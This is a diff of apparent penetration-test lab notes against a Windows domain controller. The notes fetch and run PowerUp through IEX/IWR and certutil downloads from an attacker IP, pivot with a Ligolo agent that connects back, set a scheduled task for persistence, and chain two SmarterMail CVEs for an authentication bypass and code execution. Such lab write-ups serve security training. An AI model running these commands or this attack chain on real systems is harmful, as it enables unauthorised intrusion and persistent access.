@@ -345,10 +345,30 @@ powershell -e JABjAGwAaQBlAG4AdAAgAD0AIABOAGUAdwAtAE8AYgBqAGUAYwB0ACAAUwB5AHMAdA
 
 ### PowerUP.ps1
 
+No real success.
+
 ```
 bash
 certutil -urlcache -split -f "http://10.10.15.231:8000/PowerUp.ps1" PowerUp.ps1
-IEX(IWR http://10.27.210.43:8000/PowerUp.) -UseBasicParsing  
+PS C:\Users\anderson.w\Documents> IEX(IWR -UseBasicParsing http://10.10.15.231:8000/PowerUp.ps1); Invoke-AllChecks
+
+
+ModifiablePath    : C:\Users\anderson.w\AppData\Local\Microsoft\WindowsApps
+IdentityReference : DANGLINGTREE\anderson.w
+Permissions       : {WriteOwner, Delete, WriteAttributes, Synchronize...}
+%PATH%            : C:\Users\anderson.w\AppData\Local\Microsoft\WindowsApps
+Name              : C:\Users\anderson.w\AppData\Local\Microsoft\WindowsApps
+Check             : %PATH% .dll Hijacks
+AbuseFunction     : Write-HijackDll -DllPath 
+                    'C:\Users\anderson.w\AppData\Local\Microsoft\WindowsApps\wlbsctrl.dll'
+
+DefaultDomainName    : DANGLINGTREE
+DefaultUserName      : administrator
+DefaultPassword      : 
+AltDefaultDomainName : 
+AltDefaultUserName   : 
+AltDefaultPassword   : 
+Check                : Registry Autologons
 ```
 
 ### MailService discovery through CLI
@@ -356,12 +376,6 @@ IEX(IWR http://10.27.210.43:8000/PowerUp.) -UseBasicParsing
 ~~~
 Get-CimInstance Win32_Service | Where-Object {$_.ProcessId -eq 1876} | Select-Object Name,DisplayName,State,StartMode,PathName,ProcessId
 ~~~
-
-Enumerated the target's listening sockets from the selected callback:
-
-```text
-[127.0.0.1] sliver (UNCOMFORTABLE_ROSTRUM) > netstat -T -u -l -n
-```
 
 Then narrowed the listing to TCP:
 
@@ -409,29 +423,155 @@ The `tasklist` command is a follow-up verification step; its output has not been
 **Binding matters:** `0.0.0.0:17017` and `[::]:17017` mean all IPv4/IPv6 interfaces, not loopback-only. The other listed mail-service ports bind specifically to `127.0.0.1`. A local listener does not prove external reachability: firewall rules can still block connections. The supplied evidence does not establish why 17017 was absent from the earlier scan.
 
 ### Seatbelt memory only:
+
+Nothing of value found
+
 ~~~
-IEX(IWR -UseBasicParsing http://10.10.15.231:8888/Invoke-Seatbelt.ps1); Invoke-Seatbelt -Command "-group=system"
+IEX(IWR -UseBasicParsing http://10.10.15.231:8000/PowerUp.ps1); Invoke-AllChecks
+
+
+ModifiablePath    : C:\Users\anderson.w\AppData\Local\Microsoft\WindowsApps
+IdentityReference : DANGLINGTREE\anderson.w
+Permissions       : {WriteOwner, Delete, WriteAttributes, Synchronize...}
+%PATH%            : C:\Users\anderson.w\AppData\Local\Microsoft\WindowsApps
+Name              : C:\Users\anderson.w\AppData\Local\Microsoft\WindowsApps
+Check             : %PATH% .dll Hijacks
+AbuseFunction     : Write-HijackDll -DllPath 
+                    'C:\Users\anderson.w\AppData\Local\Microsoft\WindowsApps\wlbsctrl.dll'
+
+DefaultDomainName    : DANGLINGTREE
+DefaultUserName      : administrator
+DefaultPassword      : 
+AltDefaultDomainName : 
+AltDefaultUserName   : 
+AltDefaultPassword   : 
+Check                : Registry Autologons
 ~~~
 
-### Forward the service to Kali with Chisel
 
-Use this as the Sliver equivalent of the described Chisel forward, from a live selected session (`portfwd add --bind 127.0.0.1:17017 --remote 127.0.0.1:17017`).
+### Ligolo Agent
+Let's pass ligolo agnet
+~~~
+jrios@warmonger:/tmp$ cp /usr/bin/ligolo-agent .
+python3 -m http.server 8000
+Serving HTTP on 0.0.0.0 port 8000 (http://0.0.0.0:8000/) ...
 
-Connection path:
+~~~
 
-```text
-Kali / Sliver client 127.0.0.1:17017 -> Sliver session -> DC 127.0.0.1:17017
+### Transfer file to server
+~~~
+PS C:\Users\anderson.w\Documents> certutil -urlcache -split -f "http://10.10.15.231:8000/ligolo-ng_agent_0.9.2_windows_amd64.exe" ligolo.exe
+****  Online  ****
+  000000  ...
+  744300
+CertUtil: -URLCache command completed successfully.
+~~~
+
+
+### Connect with Ligolo-Agent
+~~~
+PS C:\Users\anderson.w\Documents> .\ligolo-agent.exe -connect 10.10.15.231:9090 -ignore-cert
+
+~~~
+
+### Ligolo Proxy on Kali
+~~~
+jrios@warmonger:/tmp$ ligolo-proxy -laddr 10.10.15.231:9090 -selfcert 
+INFO[0000] Loading configuration file ligolo-ng.yaml    
+WARN[0000] Using default selfcert domain 'ligolo', beware of CTI, SOC and IoC! 
+INFO[0000] Listening on 10.10.15.231:9090               
+INFO[0000] Starting Ligolo-ng Web, API URL is set to: http://127.0.0.1:8080 
+WARN[0000] Ligolo-ng API is experimental, and should be running behind a reverse-proxy if publicly exposed. 
+    __    _             __                       
+   / /   (_)___ _____  / /___        ____  ____ _
+  / /   / / __ `/ __ \/ / __ \______/ __ \/ __ `/
+ / /___/ / /_/ / /_/ / / /_/ /_____/ / / / /_/ / 
+/_____/_/\__, /\____/_/\____/     /_/ /_/\__, /  
+        /____/                          /____/   
+
+  Made in France ♥            by @Nicocha30!
+  Version: dev
+
+ligolo-ng » INFO[0115] Agent joined.                                 id=a2deadc6df9e name="DANGLINGTREE\\anderson.w@dc" remote="10.129.154.239:53119"
+NFO[0508] Recovering agent: DANGLINGTREE\anderson.w@dc (ID: 1) 
+[Agent : DANGLINGTREE\anderson.w@dc] » tunnel_list
+┌───────────────────────────────────────────────────────────────────────────────────────────┐
+│ Active sessions and tunnels                                                               │
+├───┬──────────────────────────────────────────────────────────────────┬───────────┬────────┤
+│ # │ AGENT                                                            │ INTERFACE │ STATUS │
+├───┼──────────────────────────────────────────────────────────────────┼───────────┼────────┤
+│ 1 │ DANGLINGTREE\anderson.w@dc - 10.129.154.239:53233 - a2deadc6df9e │           │ Online │
+└───┴──────────────────────────────────────────────────────────────────┴───────────┴────────┘
+[Agent : DANGLINGTREE\anderson.w@dc] » listener_add --addr 0.0.0.0:17017 --to 127.0.0.1:17017 --tcp
+
+
+~~~
+
+### SmarterMail — service and version ID
+
+With the SmarterMail web UI reachable over the Ligolo tunnel (TCP 17017), the page source leaks the exact product build:
+
+```javascript
+var stProductVersion = "100.0.9504";
+var stProductBuild   = "9504 (Jan 8, 2026)";
 ```
 
-In a Kali terminal, test TCP connectivity:
+SmarterMail **100.0.9504** (build 9504, Jan 8 2026) — pin this version to the CVEs below before exploiting, then confirm with the [service and version exploitation](../../OSCP/03-Initial-Access/Service-Exploitation.md) method.
 
-```bash
-nc -nv 127.0.0.1 17017
+### CVE-2026-23760 + CVE-2026-24423 — auth bypass to RCE
+
+Build 9504 is vulnerable to two bugs that chain into remote command execution on the mail host:
+
+| CVE                                                               | Flaw                                            | Role in the chain                          |
+| ----------------------------------------------------------------- | ----------------------------------------------- | ------------------------------------------ |
+| [CVE-2026-23760](https://www.cve.org/CVERecord?id=CVE-2026-23760) | Authentication bypass in the password-reset API | Seize an admin session without credentials |
+| [CVE-2026-24423](https://www.cve.org/CVERecord?id=CVE-2026-24423) | Command execution via the `ConnectToHub` path   | Run commands once authenticated            |
+
+- **Chain:** bypass authentication with CVE-2026-23760 to obtain an administrative session, then drive `ConnectToHub` (CVE-2026-24423) for code execution as the SmarterMail service account.
+- **PoC:** [`MaxMnMl/smartermail-CVE-2026-23760-poc`](https://github.com/MaxMnMl/smartermail-CVE-2026-23760-poc)
+
+### Persistence — scheduled task re-launching the Ligolo agent
+
+Keep the tunnel alive across drops and reverts with a scheduled task that re-runs the agent on an interval:
+
+```cmd
+schtasks /create /tn "Updater" /tr "C:\Users\anderson.w\Documents\ligolo-agent.exe -connect 10.10.15.231:9090 -ignore-cert" /sc minute /mo 1
 ```
 
-Then configure the service client to connect to `127.0.0.1:17017`. A successful connection checks tunnel reachability; it does not identify the application protocol or version. Do not assume this port serves HTTP. Keep the Sliver client and session running; remove the forward with `portfwd rm --id <ID>` when finished.
+> [!warning] `/sc minute /mo 1` fires **every 1 minute**, not every 30 — use `/mo 30` for a 30-minute interval. Record the `Updater` task as an artifact and remove it during cleanup: `schtasks /delete /tn "Updater" /f`.
 
-**Status:** listener discovery and native `netstat` confirmation are observed. Forward creation and the Kali connection test are documented next steps, with no successful output supplied yet. See the [Sliver forwarding notes](../../OSCP/Reference/Sliver.md#reach-one-internal-service).
+See [scheduled-task persistence](../../OSCP/03-Initial-Access/Persistence.md#scheduled-tasks) and the [Ligolo pivot](../../OSCP/07-Pivoting/Pivoting-and-Lateral-Movement.md) note.
+
 
 ![[Pasted image 20261127202924.png|1108]]
 
+### Force Reset Password via API
+![[Pasted image 20261221032014.png]]
+
+### Password reset for accounts found
+~~~
+PS C:\Users\anderson.w\Documents> Get-ChildItem C:\Users -Force
+
+
+    Directory: C:\Users
+
+
+Mode                 LastWriteTime         Length Name                                            
+----                 -------------         ------ ----                                            
+d-----         3/25/2026  10:40 PM                .NET v4.5                                       
+d-----         3/25/2026  10:40 PM                .NET v4.5 Classic                               
+d-----         3/25/2026  10:19 PM                Administrator                                   
+d--hsl          4/1/2024  12:26 AM                All Users                                       
+d-----        12/21/2026   4:59 AM                anderson.w                                      
+d-rh--         3/25/2026  10:16 PM                Default                                         
+d--hsl          4/1/2024  12:26 AM                Default User                                    
+d-----         3/26/2026   2:23 PM                noah.b                                          
+d-r---         3/25/2026  10:19 PM                Public                                          
+d-----         3/27/2026   5:53 PM                svc_mail                                        
+-a-hs-          4/1/2024  12:01 AM            174 desktop.ini   
+~~~
+
+### POST Request
+![[Pasted image 20261221033505.png]]
+
+![[Pasted image 20261221033544.png]]
